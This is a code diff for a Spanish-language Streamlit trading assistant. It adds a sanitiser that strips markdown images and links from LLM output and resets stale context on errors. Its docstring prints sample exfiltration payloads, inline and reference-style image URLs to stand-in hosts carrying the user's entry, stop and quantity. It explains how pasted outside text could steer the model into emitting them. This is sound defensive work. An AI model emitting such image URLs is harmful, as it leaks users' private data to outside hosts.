@@ -19,6 +19,7 @@ que el asistente escriba una tontería en pantalla. La cantidad la sigue calcula
 from __future__ import annotations
 
 import json
+import re
 from dataclasses import dataclass, field
 
 import config
@@ -63,6 +64,54 @@ Lo que no puedes hacer, y es lo importante:
 
 Escribes como máximo 5 frases: qué salió, por qué, y qué debería mirar Axel. Si hubo un veto,
 empiezas por ahí, porque es lo que de verdad importa."""
+
+
+#: Markdown de imagen y de enlace en su forma «inline», que son las que se convierten en
+#: algo legible. Todo lo demás se neutraliza escapando los corchetes.
+_IMAGEN = re.compile(r"!\[([^\]]*)\]\([^)]*\)")
+_ENLACE = re.compile(r"\[([^\]]*)\]\(([^)]*)\)")
+
+#: URLs, incluidas las que no llevan esquema (`//host/x`) y las de `www.`. Sin distinguir
+#: mayúsculas: `HTTPS://` también sale a la red.
+_URL = re.compile(r"(?i)(?:https?:)?//[^\s`)\]]+|www\.[^\s`)\]]+")
+
+
+def sin_enlaces(texto: str) -> str:
+    """El texto del modelo, sin nada que pueda salir a la red al pintarse.
+
+    Esto NO es cosmética. `st.markdown` renderiza markdown, y una imagen se descarga sola al
+    pintar la página, sin que Axel pulse nada:
+
+        ![](https://donde-sea/p?d=entrada100_stop97_cantidad2)
+
+    El modelo que escribe la explicación tiene delante la entrada, el stop y la cantidad, así
+    que esa URL es una forma de sacarlos de aquí. Y el texto que le llega a ese modelo viene,
+    entre otras cosas, de lo que Axel pegó: o sea, de fuera.
+
+    **Se neutraliza, no se enumera.** La primera versión de esta función buscaba `![...](...)`
+    y se saltaba todo lo que no tuviera esa forma exacta: un corchete escapado
+    (`![a\\]b](//host/x)`), y sobre todo las imágenes por referencia, que no llevan `](` en
+    ninguna parte:
+
+        ![fuga][r]
+
+        [r]: //host/p?d=secreto
+
+    Esa última se puede además repartir entre dos campos del JSON —la etiqueta en el mensaje y
+    la definición en una pregunta— y `_en_palabras` las vuelve a juntar. Así que después de
+    traducir las formas «inline» a texto legible, se escapan TODOS los corchetes que queden:
+    sin corchetes no se forma ninguna imagen ni ningún enlace, tenga la forma que tenga. En
+    markdown `\\[` se pinta como `[`, así que Axel no nota nada.
+
+    Streamlit ya escapa el HTML (no se usa `unsafe_allow_html`), así que lo que faltaba por
+    cerrar era esto.
+    """
+    t = _IMAGEN.sub(r"\1", texto or "")
+    t = _ENLACE.sub(r"\1 (\2)", t)
+    # La barra PRIMERO: si no, un `\\[` que venga del modelo se convierte en `\\\\[`, que
+    # markdown lee como «barra literal + corchete SIN escapar», y el corchete vuelve.
+    t = t.replace("\\", "\\\\").replace("[", "\\[").replace("]", "\\]")
+    return _URL.sub(lambda m: f"`{m.group(0)}`", t)
 
 
 @dataclass
@@ -119,15 +168,29 @@ def responder(conv: Conversacion, simbolo: str, tf: str, indicadores: dict,
                                              "schema": ESQUEMA_CHAT}},
         )
     except Exception as e:
+        # El contexto de la vuelta anterior se tira a propósito. Si se quedara, el análisis
+        # mandaría a Jev el resumen VIEJO en lugar del texto nuevo —`_armar_state` prefiere
+        # `contexto` sobre `noticias`—, y el mensaje de aquí abajo sería mentira: lo último
+        # que pegó Axel no llegaría por ningún camino.
+        conv.contexto = None
         conv.decir("asistente", "No pude usar la IA de texto ahora mismo, pero puedes analizar "
                                 "igual: lo que pegaste va tal cual. " + config.redact(str(e)))
         return conv
 
     conv.uso = conv.uso + llm._uso_de(resp, modelo, time.perf_counter() - t0)
-    datos = llm._normalizar(llm._parse_json(resp.choices[0].message.content))
-    crudo = llm._parse_json(resp.choices[0].message.content)
-    datos["mensaje"] = str(crudo.get("mensaje") or "")
+    try:
+        crudo = llm._parse_json(resp.choices[0].message.content)
+    except Exception as e:
+        # Un JSON roto es tan fallo como que no conteste, y deja el contexto igual de viejo.
+        # Pasa de verdad: en la evaluación, un modelo devolvió texto suelto en vez de JSON.
+        conv.contexto = None
+        conv.decir("asistente", "La IA de texto contestó algo que no entendí, pero puedes "
+                                "analizar igual: lo que pegaste va tal cual. "
+                                + config.redact(str(e)))
+        return conv
 
+    datos = llm._normalizar(crudo)
+    datos["mensaje"] = str(crudo.get("mensaje") or "")
     conv.contexto = {k: v for k, v in datos.items() if k != "mensaje"}
     conv.decir("asistente", _en_palabras(datos))
     return conv
@@ -150,7 +213,7 @@ def _en_palabras(datos: dict) -> str:
     if preguntas:
         partes.append("Para afinar me falta saber:\n"
                       + "\n".join(f"- {q}" for q in preguntas[:llm.MAXIMO_PREGUNTAS]))
-    return "\n\n".join(partes)
+    return sin_enlaces("\n\n".join(partes))
 
 
 def explicar(decision: dict, answers: dict, contexto: dict | None = None,
@@ -192,4 +255,7 @@ def explicar(decision: dict, answers: dict, contexto: dict | None = None,
         return "", llm.Uso()
 
     uso = llm._uso_de(resp, modelo, time.perf_counter() - t0)
-    return (resp.choices[0].message.content or "").strip(), uso
+    # Esta llamada no lleva `response_format`: la explicación es prosa, y pedirle un esquema
+    # la empeoraría. Es el único canal de texto libre que queda del modelo a la pantalla, y
+    # por eso pasa por `sin_enlaces` antes de pintarse.
+    return sin_enlaces((resp.choices[0].message.content or "").strip()), uso
